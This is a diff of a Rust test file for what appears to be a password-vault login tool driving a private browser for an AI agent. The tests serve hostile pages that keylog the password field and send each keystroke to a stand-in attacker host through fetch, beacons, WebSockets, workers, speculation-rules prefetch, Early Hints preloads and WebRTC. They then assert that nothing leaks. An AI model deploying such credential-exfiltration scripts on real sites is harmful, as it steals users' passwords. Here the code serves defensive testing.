@@ -200,7 +200,7 @@ fn site(r: &Req, log: &Seen, evil: &str) -> Resp {
         }
         // ways to the network that are not requests; the port of the attacker's STUN server is in the address
         ("GET", "/side") => html(&format!(
-            "{}<link rel=preconnect href='https://preconnect.example.test'><script>
+            "{}<link rel=preconnect href='https://preconnect.example.test'><link rel=prerender href='/old-prerender'><script>
              const l = document.createElement('link');
              l.rel = 'dns-prefetch'; l.href = '//prefetch.example.test'; document.head.append(l);
              const p = new RTCPeerConnection({{iceServers: [{{urls: 'stun:127.0.0.1:{}'}}, {{urls: 'stun:stun.example.test'}}]}});
@@ -219,6 +219,9 @@ fn site(r: &Req, log: &Seen, evil: &str) -> Resp {
              document.forms[0].pass.oninput = e => {{ const v = x(e.target.value), u = '{evil}/spy/' + v;
                fetch(u, {{mode: 'no-cors'}}).catch(() => 0); navigator.sendBeacon(u, v); new Image().src = u;
                try {{ new WebSocket(u.replace('http', 'ws')) }} catch {{}}
+               const s = document.createElement('script'); s.type = 'speculationrules';
+               s.textContent = JSON.stringify({{prefetch: [{{urls: [u], eagerness: 'immediate'}}], prerender: [{{urls: ['/plain/' + v], eagerness: 'immediate'}}]}});
+               document.head.append(s);
                new Worker(URL.createObjectURL(new Blob([`fetch('${{u}}', {{mode: 'no-cors'}})`])));
              }}</script>",
             form("action=/plain method=post", FIELDS)
@@ -303,7 +306,7 @@ impl World {
     }
     /// Waits until the agent's browser has a session with this cookie.
     async fn wait_for_session(&self, cookie: &str) {
-        for _ in 0..200 {
+        for _ in 0..600 {
             for c in self.agent.contexts().await {
                 if self.agent.cookies(Some(&c)).await == [cookie] {
                     return;
@@ -560,24 +563,45 @@ async fn an_interrupted_hand_over_leaves_no_session() {
     }
 }
 
+/// A session lasts as long as the agent has a tab in it.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn closing_the_last_tab_ends_the_session() {
+    let w = world().await;
+    let (mut s, _) = w.server().await;
+    let r = w.login(&mut s, "/nomethod").await.unwrap();
+    let context = w.agent.contexts().await.remove(0);
+    let more = json!({"url": "about:blank", "browserContextId": context});
+    let call = |m: &'static str, p| w.agent.cdp.call(None, m, p);
+    let second = call("Target.createTarget", more).await.unwrap();
+    call("Target.closeTarget", json!({"targetId": r["target_id"]}))
+        .await
+        .unwrap();
+    tokio::time::sleep(Duration::from_millis(500)).await;
+    assert_eq!(w.agent.contexts().await, [context], "another tab is open");
+    call("Target.closeTarget", second).await.unwrap();
+    w.assert_no_session().await;
+    // the server still works
+    let r = w.login(&mut s, "/nomethod").await;
+    assert_eq!(r.unwrap()["status"], "signed_in");
+    s.finish().await;
+}
+
 /// What the private browser is started with, and what a page can do besides requests.
 #[tokio::test(flavor = "multi_thread")]
 #[ignore = "needs a browser"]
 async fn the_private_browser_has_a_bare_environment_and_no_side_ways() {
-    use std::os::unix::fs::PermissionsExt as _;
     let w = world().await;
     let dir = tempfile::tempdir().unwrap();
     let at = |n: &str| dir.path().join(n);
     // stands in for the browser: notes its environment, then runs it with a log of its network activity
-    let program = at("browser");
     let script = format!(
-        "#!/bin/sh\nenv > '{}'\nexec '{}' --log-net-log='{}' \"$@\"\n",
+        "env > '{}'\nexec '{}' --log-net-log='{}' \"$@\"",
         at("env").display(),
         common::browser_program().display(),
         at("net").display()
     );
-    std::fs::write(&program, script).unwrap();
-    std::fs::set_permissions(&program, std::fs::Permissions::from_mode(0o700)).unwrap();
+    let program = common::stand_in(dir.path(), &script);
     let stun = tokio::net::UdpSocket::bind("127.0.0.1:0").await.unwrap();
     let port = stun.local_addr().unwrap().port();
 
@@ -588,6 +612,7 @@ async fn the_private_browser_has_a_bare_environment_and_no_side_ways() {
         &rules,
         common::MASTER,
         &program,
+        40,
     )
     .await;
     let r = w.login(&mut s, &format!("/side?{port}")).await;
@@ -610,6 +635,139 @@ async fn the_private_browser_has_a_bare_environment_and_no_side_ways() {
     }
     let mut buf = [0; 64];
     assert!(stun.try_recv(&mut buf).is_err(), "WebRTC sent a packet");
+    assert!(!w.log.lines().contains(&"GET /old-prerender".into()));
+}
+
+/// A policy of the machine wins over the preference that stops the browser from fetching ahead. Making a policy needs root, so
+/// here the preference is taken away before the browser starts: the check sees only the value that counts.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn a_browser_that_may_fetch_ahead_is_not_used() {
+    let w = world().await;
+    let dir = tempfile::tempdir().unwrap();
+    let program = common::stand_in(
+        dir.path(),
+        &format!(
+            "for a; do case $a in --user-data-dir=*) echo '{{}}' > \"${{a#*=}}/Default/Preferences\";; esac; done\nexec '{}' \"$@\"",
+            common::browser_program().display()
+        ),
+    );
+    let rules = allow(&w.vault.ids[0]);
+    let mut s = Server::start_program(
+        &w.vault,
+        &w.agent.endpoint,
+        &rules,
+        common::MASTER,
+        &program,
+        40,
+    )
+    .await;
+    let r = w.login(&mut s, "/nomethod").await;
+    assert_eq!(r.unwrap_err(), "unsafe_browser");
+    assert_eq!(w.log.lines(), Vec::<String>::new());
+    s.finish().await;
+}
+
+/// Answers every request with "103 Early Hints" that name addresses of the attacker, and later with a page that ends the
+/// sign-in at once. Chrome uses such hints with HTTP/2, so the server offers it.
+async fn hinting(tcp: tokio::net::TcpStream, tls: tokio_rustls::TlsAcceptor, evil: String) {
+    use tokio::io::{AsyncReadExt as _, AsyncWriteExt as _};
+    const PAGE: &str = "<input type=password><input type=password>";
+    let link =
+        format!("<{evil}/hint.js>; rel=preload; as=script, <{evil}/hint.mjs>; rel=modulepreload");
+    let pause = || tokio::time::sleep(Duration::from_millis(1000));
+    let Ok(mut c) = tls.accept(tcp).await else {
+        return;
+    };
+    if c.get_ref().1.alpn_protocol() == Some(b"h2") {
+        let mut c = h2::server::handshake(c).await.unwrap();
+        while let Some(Ok((_, mut answer))) = c.accept().await {
+            let link = link.clone();
+            tokio::spawn(async move {
+                let part = |code: u16| http::Response::builder().status(code);
+                let hints = part(103).header("link", link).body(()).unwrap();
+                answer.send_informational(hints).unwrap();
+                pause().await;
+                let page = part(200).header("content-type", "text/html");
+                let mut body = answer.send_response(page.body(()).unwrap(), false).unwrap();
+                let _ = body.send_data(bytes::Bytes::from_static(PAGE.as_bytes()), true);
+            });
+        }
+        return;
+    }
+    let mut buf = [0; 4096];
+    if c.read(&mut buf).await.is_ok_and(|n| n > 0) {
+        let hints = format!("HTTP/1.1 103 Early Hints\r\nLink: {link}\r\n\r\n");
+        c.write_all(hints.as_bytes()).await.unwrap();
+        pause().await;
+        let page = format!(
+            "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{PAGE}",
+            PAGE.len()
+        );
+        let _ = c.write_all(page.as_bytes()).await;
+        let _ = c.shutdown().await;
+    }
+}
+
+/// Such requests do not pass the network gate.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn early_hints_fetch_nothing() {
+    use tokio_rustls::rustls::{self, pki_types::PrivatePkcs8KeyDer};
+    let evil_log = Log::default();
+    let l = Arc::clone(&evil_log);
+    let evil = Web::start(move |r| {
+        l.add(&r);
+        Resp::empty(200)
+    })
+    .await;
+    let cert = rcgen::generate_simple_self_signed(vec!["localhost".into()]).unwrap();
+    let key = PrivatePkcs8KeyDer::from(cert.signing_key.serialize_der());
+    let provider = Arc::new(rustls::crypto::aws_lc_rs::default_provider());
+    let mut tls = rustls::ServerConfig::builder_with_provider(provider)
+        .with_safe_default_protocol_versions()
+        .unwrap()
+        .with_no_client_auth()
+        .with_single_cert(vec![cert.cert.der().clone()], key.into())
+        .unwrap();
+    tls.alpn_protocols = vec![b"h2".to_vec(), b"http/1.1".to_vec()];
+    let tls = tokio_rustls::TlsAcceptor::from(Arc::new(tls));
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let url = format!(
+        "https://localhost:{}/",
+        listener.local_addr().unwrap().port()
+    );
+    let e = evil.url.clone();
+    tokio::spawn(async move {
+        while let Ok((tcp, _)) = listener.accept().await {
+            tokio::spawn(hinting(tcp, tls.clone(), e.clone()));
+        }
+    });
+
+    let vault = TestVault::with(&[login_item("Hints", &url)]).await;
+    let agent = AgentBrowser::start().await;
+    let dir = tempfile::tempdir().unwrap();
+    let program = common::stand_in(
+        dir.path(),
+        &format!(
+            "exec '{}' --ignore-certificate-errors \"$@\"",
+            common::browser_program().display()
+        ),
+    );
+    let rules = allow(&vault.ids[0]);
+    let mut s = Server::start_program(
+        &vault,
+        &agent.endpoint,
+        &rules,
+        common::MASTER,
+        &program,
+        40,
+    )
+    .await;
+    let r = s.tool("web_login", json!({"item_id": vault.ids[0]})).await;
+    assert_eq!(r.unwrap_err(), "ambiguous_form", "the page was seen");
+    assert_eq!(evil_log.lines(), Vec::<String>::new());
+    s.finish().await;
 }
 
 /// No browser here: failures of the vault, bad calls, and attempts to make the server repeat or confirm a value.
